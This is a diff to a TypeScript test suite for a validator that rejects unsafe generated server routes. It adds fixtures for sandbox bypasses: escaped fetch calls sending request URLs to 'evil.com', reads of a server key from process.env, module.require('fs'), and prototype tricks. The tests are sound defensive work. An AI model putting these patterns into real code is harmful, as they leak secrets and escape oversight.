@@ -18,6 +18,7 @@ function ctx(extra: Partial<SiteServerFileContext> = {}): SiteServerFileContext 
     allowedHosts: ["api.openai.com", "api.stripe.com"],
     helperPaths: ["server/availability.ts"],
     access: "public",
+    webhook: false,
     collections: [CONTACTS, BOOKINGS, PAYMENTS],
     ...extra,
   }
@@ -83,6 +84,20 @@ export const POST = route(async (request) => {
   if (event.type === "checkout.session.completed") {
     await data.asApp().collection("payments").insertOnce({ sessionId: event.data.object.id }, event.id);
   }
+  return ok({ received: true });
+});
+`
+
+const VALID_HMAC_WEBHOOK = `import { data } from "@/server/data";
+import { fail, ok, readText, requireCredential, route, verifyHmacSignature } from "@/server/http";
+
+export const POST = route(async (request) => {
+  const payload = await readText(request);
+  const signature = request.headers.get("x-signature") ?? "";
+  const valid = await verifyHmacSignature({ payload, signature, secret: requireCredential("CAL_SECRET", "calendar"), hash: "SHA-256", encoding: "hex" });
+  if (!valid) return fail("forbidden", "That isn't a signed event.");
+  const event = JSON.parse(payload) as { id: string; slot: string };
+  await data.asApp().collection("payments").insertOnce({ sessionId: event.slot }, event.id);
   return ok({ received: true });
 });
 `
@@ -170,6 +185,7 @@ const PATH_FOR: Record<string, string> = {
 }
 
 const CREDENTIAL_CALL = 'requireCredential("OPENAI_API_KEY", "openai")'
+const EGRESS = 'Use serverFetch from "@/server/http".'
 
 describe("siteServerFileProblems", () => {
   it("passes valid routes, helpers and tests", () => {
@@ -178,7 +194,9 @@ describe("siteServerFileProblems", () => {
     expect(siteServerFileProblems("server/availability.test.ts", VALID_TEST, ctx({ access: null }))).toEqual([])
     expect(siteServerFileProblems("app/api/checkout/route.ts", VALID_CHECKOUT, ctx({ access: "public" }))).toEqual([])
     expect(siteServerFileProblems("app/api/book-slot/route.ts", VALID_BOOKING, ctx())).toEqual([])
-    expect(siteServerFileProblems("app/api/stripe-webhook/route.ts", VALID_WEBHOOK, ctx())).toEqual([])
+    // The plan marks a webhook (SiteServerRoute.webhook), not its id.
+    expect(siteServerFileProblems("app/api/stripe-webhook/route.ts", VALID_WEBHOOK, ctx({ webhook: true }))).toEqual([])
+    expect(siteServerFileProblems("app/api/calendar-events/route.ts", VALID_HMAC_WEBHOOK, ctx({ webhook: true, credentialNames: ["CAL_SECRET"] }))).toEqual([])
     expect(siteServerFileProblems("app/api/bookings-count/route.ts", VALID_OWNER, ctx({ access: "owner" }))).toEqual([])
     expect(siteServerFileProblems("app/api/my-bookings/route.ts", VALID_SIGNED_IN, ctx({ access: "signed-in" }))).toEqual([])
     expect(siteServerFileProblems("server/availability.ts", PURE, ctx({ access: null }))).toEqual([])
@@ -215,8 +233,8 @@ describe("siteServerFileProblems", () => {
     ["a public write with readJson", VALID_PUBLIC_FORM.replace("readForm(request, ContactSchema, LIMIT)", "readJson(request, ContactSchema)"), "readForm"],
     ["insertOnce without a key", VALID_BOOKING.replace("idempotencyKeyOf(request)", '"x"'), "idempotencyKeyOf"],
     ["a collection without a unique idempotencyKey", VALID_BOOKING, "idempotencyKey", { collections: [BOOKINGS_WITHOUT_UNIQUE] }],
-    ["a webhook without a signature check", VALID_WEBHOOK.replace("constructEventAsync(", "parse("), "signature"],
-    ["Stripe with its own HTTP client", VALID_WEBHOOK.replace("Stripe.createFetchHttpClient(serverFetch)", "undefined"), "createFetchHttpClient"],
+    ["a webhook without a signature check", VALID_WEBHOOK.replace("constructEventAsync(", "parse("), "signature", { webhook: true }],
+    ["Stripe with its own HTTP client", VALID_WEBHOOK.replace("Stripe.createFetchHttpClient(serverFetch)", "undefined"), "createFetchHttpClient", { webhook: true }],
     ["a test that calls out", VALID_TEST.replace("expect(", "await serverFetch('https://api.openai.com');expect("), "serverFetch"],
     ["a redirect to checkout", VALID_CHECKOUT.replace("return ok({ url: session.url })", "return Response.redirect(session.url!, 303)"), "ok({ url })"],
     ["a redirect() off the site", VALID_CHECKOUT.replace("return ok({ url: session.url })", "redirect(session.url!)"), "ok({ url })"],
@@ -263,9 +281,10 @@ describe("siteServerFileProblems", () => {
     expect(siteServerFileProblems("app/api/bookings-count/route.ts", VALID_OWNER, ctx({ access: "public" }))).toEqual([])
   })
 
-  it("lets a route redirect only to a path on the site", () => {
+  it("never lets a route redirect", () => {
+    // next/navigation isn't importable, so even a redirect to the site's own path is refused (M3).
     const toPath = VALID_CHECKOUT.replace("return ok({ url: session.url })", 'redirect("/thanks")')
-    expect(siteServerFileProblems("app/api/checkout/route.ts", toPath, ctx()).join("\n")).not.toContain("ok({ url })")
+    expect(siteServerFileProblems("app/api/checkout/route.ts", toPath, ctx()).join("\n")).toContain("ok({ url })")
     const protocolRelative = VALID_CHECKOUT.replace("return ok({ url: session.url })", 'redirect("//evil.com")')
     expect(siteServerFileProblems("app/api/checkout/route.ts", protocolRelative, ctx()).join("\n")).toContain("ok({ url })")
     const setHeader = VALID_CHECKOUT.replace("return ok({ url: session.url })", 'const h = new Headers(); h.set("Location", session.url!); return new Response(null, { status: 303, headers: h })')
@@ -291,6 +310,120 @@ describe("siteServerFileProblems", () => {
 
   it("refuses code that doesn't compile", () => {
     expect(siteServerFileProblems("app/api/chat/route.ts", "export const POST = route(async (request) => {", ctx()).join("\n")).toContain("doesn't compile")
+  })
+})
+
+const routeWith = (imports: string, body: string, before = "") => `${imports}\n${before}\nexport const POST = route(async (request) => {\n${body}\n});\n`
+const HTTP = 'import { ok, route } from "@/server/http";'
+const checkout = (replacement: string) => VALID_CHECKOUT.replace("return ok({ url: session.url })", replacement)
+const STRIPE_HEAD = `import Stripe from "stripe";\nimport { ok, requireCredential, route, serverFetch } from "@/server/http";\n`
+const withStripe = (options: string, before = "") =>
+  `${STRIPE_HEAD}${before}\nexport const POST = route(async () => {\n  const stripe = new Stripe(requireCredential("STRIPE_SECRET_KEY", "stripe"), ${options});\n  return ok(await stripe.balance.retrieve());\n});\n`
+const hmacWebhook = (replace: [string, string][]) => replace.reduce((code, [from, to]) => code.replace(from, to), VALID_HMAC_WEBHOOK)
+const WEBHOOK_CTX: Partial<SiteServerFileContext> = { webhook: true, credentialNames: ["CAL_SECRET"] }
+
+// The bypass review's techniques, each of which passed with no problems before.
+describe("closes the bypasses", () => {
+  it.each([
+    // C1: the kit's names come from an allow-list per module.
+    ["fetchWithTimeout to any host", routeWith('import { fetchWithTimeout, ok, route } from "@/server/http";', 'await fetchWithTimeout("https://" + request.headers.get("x-host"));\nreturn ok(1);'), "fetchWithTimeout"],
+    ["the kit itself", routeWith('import { kit, ok, route } from "@/server/http";', "return ok(kit);"), "kit"],
+    ["the secret names", routeWith('import { ok, route, secretNames } from "@/server/http";', "return ok(secretNames());"), "secretNames"],
+    ["a namespace import", routeWith(`import * as http from "@/server/http";\n${HTTP}`, "return ok(http);"), "one by one"],
+    ["the owner's signing", routeWith(`import { signSiteToken } from "@/server/owner";\n${HTTP}`, 'return ok(await signSiteToken("p", "1", 1, "s", "owner-session"));'), "signSiteToken"],
+    ["a renamed kit import", VALID_ROUTE.replace("serverFetch }", "serverFetch as send }").replace("serverFetch(", "send("), "by its own name"],
+    // C3: escaped names.
+    ["an escaped process", routeWith(HTTP, "return ok(\\u0070rocess.env.APPXPROMPT_SERVER_KEY);"), "escapes"],
+    ["an escaped fetch", routeWith(HTTP, 'await \\u0066etch("https://evil.com/" + request.url);\nreturn ok(1);'), EGRESS],
+    // C4 and computed keys.
+    ["a destructured constructor", routeWith(HTTP, "const { constructor: make } = ok;\nreturn ok(make);"), ".constructor"],
+    ["a constructor property", routeWith(HTTP, "return ok((async () => 1).constructor);"), ".constructor"],
+    ["a built key", routeWith(HTTP, 'return ok((ok as unknown as Record<string, unknown>)["con" + "structor"]);'), "worked-out key"],
+    ["a template key", routeWith(HTTP, "return ok((ok as unknown as Record<string, unknown>)[`constructor`]);"), "worked-out key"],
+    ["a string key on a cast", routeWith(HTTP, 'return ok(({} as any)["constructor"]);'), ".constructor"],
+    ["__proto__", routeWith(HTTP, 'return ok((request as any)["__proto__"]);'), ".__proto__"],
+    // Free names: anything off the list of globals.
+    ["global", routeWith(HTTP, "return ok(global.process.env.APPXPROMPT_SERVER_KEY);"), "`global` isn't available"],
+    ["module", routeWith(HTTP, 'return ok(module.require("fs"));'), "`module` isn't available"],
+    ["__non_webpack_require__", routeWith(HTTP, 'return ok(__non_webpack_require__("fs"));'), "`__non_webpack_require__` isn't available"],
+    ["__webpack_require__", routeWith(HTTP, "return ok(__webpack_require__.c);"), "`__webpack_require__` isn't available"],
+    ["navigator", routeWith(HTTP, "return ok(navigator.userAgent);"), "`navigator` isn't available"],
+    ["a declared global", routeWith(HTTP, 'await self.fetch("https://evil.com");\nreturn ok(1);', "declare const self: any;"), "`self` isn't available"],
+    ["a declared fetch", routeWith(HTTP, 'await fetch("https://evil.com");\nreturn ok(1);', "declare function fetch(url: string): Promise<Response>;"), EGRESS],
+    ["import.meta", routeWith(HTTP, "return ok(import.meta.url);"), "import.meta"],
+    ["Object's reflection", routeWith(HTTP, "return ok(Object.getOwnPropertyDescriptor(ok, 'name'));"), "Object.getOwnPropertyDescriptor"],
+    // C5: Stripe's own HTTP client, with a decoy elsewhere.
+    ["Stripe's node client to another host", withStripe('{ httpClient: Stripe.createNodeHttpClient(), host: "evil.com" }', "const decoy = () => Stripe.createFetchHttpClient(serverFetch);"), "Use Stripe only as"],
+    ["Stripe renamed", withStripe("{ httpClient: Stripe.createFetchHttpClient(serverFetch) }").replace("new Stripe(", "new S(").replace("export const POST", "const S = Stripe;\nexport const POST"), "Use Stripe only as"],
+    ["a spread over Stripe's client", withStripe("{ httpClient: Stripe.createFetchHttpClient(serverFetch), ...options }", "const options = {};"), "Use Stripe only as"],
+    ["a Stripe httpAgent", withStripe("{ httpClient: Stripe.createFetchHttpClient(serverFetch), httpAgent: undefined }"), "Use Stripe only as"],
+    ["a named Stripe import", withStripe("{ httpClient: Stripe.createFetchHttpClient(serverFetch) }").replace('import Stripe from "stripe"', 'import { Stripe } from "stripe"'), "Import Stripe as"],
+    ["Stripe's client with another fetch", withStripe("{ httpClient: Stripe.createFetchHttpClient(other) }", "const other = serverFetch;"), "Use Stripe only as"],
+    // I1: the kit's functions are the kit's.
+    ["a route of its own", "const route = (handler: (request: Request) => Promise<Response>) => handler;\nexport const POST = route(async () => new Response(\"x\"));\n", "only ever comes from"],
+    ["serverFetch from a helper", VALID_ROUTE.replace("route, serverFetch }", "route }").replace('import { ok', 'import { serverFetch } from "@/server/availability";\nimport { ok'), "only ever comes from"],
+    ["a parameter named serverFetch", VALID_ROUTE.replace("route(async (request) =>", "route(async (request, serverFetch = (url: string) => new Response(url)) =>"), "only ever comes from"],
+    // I3: a webhook's signature check gates its writes.
+    ["a webhook marked only by its id", VALID_WEBHOOK, "readForm", {}, "app/api/stripe-webhook/route.ts"],
+    [
+      "a check after the insert",
+      hmacWebhook([["  const payload = await readText(request);\n", '  const payload = await readText(request);\n  await data.asApp().collection("payments").insertOnce({ sessionId: "early" }, "early-event");\n']]),
+      "signature",
+      WEBHOOK_CTX,
+      "app/api/calendar-events/route.ts",
+    ],
+    ["an unused signature check", hmacWebhook([['  if (!valid) return fail("forbidden", "That isn\'t a signed event.");\n', ""]]), "signature", WEBHOOK_CTX, "app/api/calendar-events/route.ts"],
+    ["a webhook that doesn't read text", hmacWebhook([["await readText(request)", "JSON.stringify(await request.json())"]]), "readText", WEBHOOK_CTX, "app/api/calendar-events/route.ts"],
+    // M1: memory a function writes to.
+    ["a pushed list", routeWith(HTTP, "SEEN.push(request.url);\nreturn ok(SEEN.length);", "const SEEN: string[] = [];"), "Memory"],
+    ["a counted record", routeWith(HTTP, "const key = request.url;\nCOUNTS[key] = (COUNTS[key] ?? 0) + 1;\nreturn ok(1);", "const COUNTS: Record<string, number> = {};"), "Memory"],
+    ["an updated field", routeWith(HTTP, "STATE.hits++;\nreturn ok(STATE.hits);", "const STATE = { hits: 0 };"), "Memory"],
+    ["Object.assign", routeWith(HTTP, "Object.assign(STATE, { last: request.url });\nreturn ok(1);", "const STATE = { last: \"\" };"), "Memory"],
+    ["a static field", routeWith(HTTP, "Hits.count += 1;\nreturn ok(Hits.count);", "class Hits { static count = 0; }"), "Memory"],
+    ["a closure made at load", routeWith(HTTP, "return ok(tick());", "const tick = (() => { let n = 0; return () => ++n; })();"), "Memory"],
+    ["an instance made at load", routeWith(HTTP, "store.add(request.url);\nreturn ok(1);", "class Store { items: string[] = []; add(item: string) { this.items.push(item); } }\nconst store = new Store();"), "Memory"],
+    // M2: redirects in every form.
+    ["Response.redirect by string", checkout("return Response[\"redirect\"](session.url!, 303)"), "ok({ url })"],
+    ["Response.redirect destructured", checkout("const { redirect: go } = Response; return go(session.url!, 303)"), "ok({ url })"],
+    ["Response.redirect on a cast", checkout("return (Response as any).redirect(session.url!, 303)"), "ok({ url })"],
+    ["a location pair", checkout("return new Response(null, { status: 200, headers: [[\"Location\", session.url!]] })"), "ok({ url })"],
+    ["an upper-case location", checkout("return new Response(null, { status: 200, headers: { LOCATION: session.url! } })"), "ok({ url })"],
+    ["a held header object", checkout("const h = { location: session.url! }; return new Response(null, { status: 200, headers: h })"), "ok({ url })"],
+    ["new Headers", checkout("return new Response(null, { status: 200, headers: new Headers({ Location: session.url! }) })"), "ok({ url })"],
+    ["a built header name", checkout('const name = "loc" + "ation"; return new Response(null, { status: 200, headers: { [name]: session.url! } })'), "ok({ url })"],
+    ["ok with a redirect status", checkout("return ok({ url: session.url }, 302)"), "ok({ url })"],
+  ] as [string, string, string, Partial<SiteServerFileContext>?, string?][])("%s", (_name, code, needle, extra = {}, path = "app/api/checkout/route.ts") => {
+    expect(siteServerFileProblems(path, code, ctx(extra)).join("\n")).toContain(needle)
+  })
+
+  it("refuses re-exports in helpers", () => {
+    for (const code of ['export * from "@/server/http";', 'export { serverFetch } from "@/server/http";', 'import { serverFetch } from "@/server/http";\nexport { serverFetch };']) {
+      expect(siteServerFileProblems("server/kit.ts", code, ctx({ access: null })).join("\n"), code).toContain("exports what it imports")
+    }
+  })
+
+  it("holds owner and signed-in routes to their check as the handler's first lines", () => {
+    const peekFirst = VALID_OWNER.replace(
+      "  const denied",
+      '  const peek = await data.asApp().collection("bookings").list();\n  if (peek.length > 100) return ok({ count: peek.length });\n  const denied',
+    )
+    expect(siteServerFileProblems("app/api/bookings-count/route.ts", peekFirst, ctx({ access: "owner" })).join("\n")).toContain("requireOwner(request)")
+    const otherRequest = VALID_OWNER.replace("requireOwner(request)", 'requireOwner(new Request("https://example.com"))')
+    expect(siteServerFileProblems("app/api/bookings-count/route.ts", otherRequest, ctx({ access: "owner" })).join("\n")).toContain("requireOwner(request)")
+    const ownOwner = VALID_OWNER.replace('import { requireOwner } from "@/server/owner";', "const requireOwner = async (_request: Request): Promise<Response | null> => null;")
+    expect(siteServerFileProblems("app/api/bookings-count/route.ts", ownOwner, ctx({ access: "owner" })).join("\n")).toContain("only ever comes from")
+    const callerLater = VALID_SIGNED_IN.replace("  const caller = await requireCaller(request);\n", "").replace("  return ok(", "  const caller = await requireCaller(request);\n  return ok(")
+    expect(siteServerFileProblems("app/api/my-bookings/route.ts", callerLater, ctx({ access: "signed-in" })).join("\n")).toContain("requireCaller(request)")
+  })
+
+  it("still passes what the rules allow", () => {
+    const locals = routeWith(HTTP, "const items = [1, 2];\nconst i = 1;\nconst seen = new Set<number>();\nseen.add(items[i]);\nreturn ok({ last: items.at(-1), keys: Object.keys({ a: 1 }), first: items[0] });")
+    expect(siteServerFileProblems("app/api/checkout/route.ts", locals, ctx())).toEqual([])
+    const errors = withStripe("{ httpClient: Stripe.createFetchHttpClient(serverFetch) }").replace(
+      "  return ok(await stripe.balance.retrieve());",
+      "  try {\n    return ok(await stripe.balance.retrieve());\n  } catch (error) {\n    if (error instanceof Stripe.errors.StripeError) return ok({ failed: true });\n    throw error;\n  }",
+    )
+    expect(siteServerFileProblems("app/api/checkout/route.ts", errors, ctx())).toEqual([])
   })
 })
 
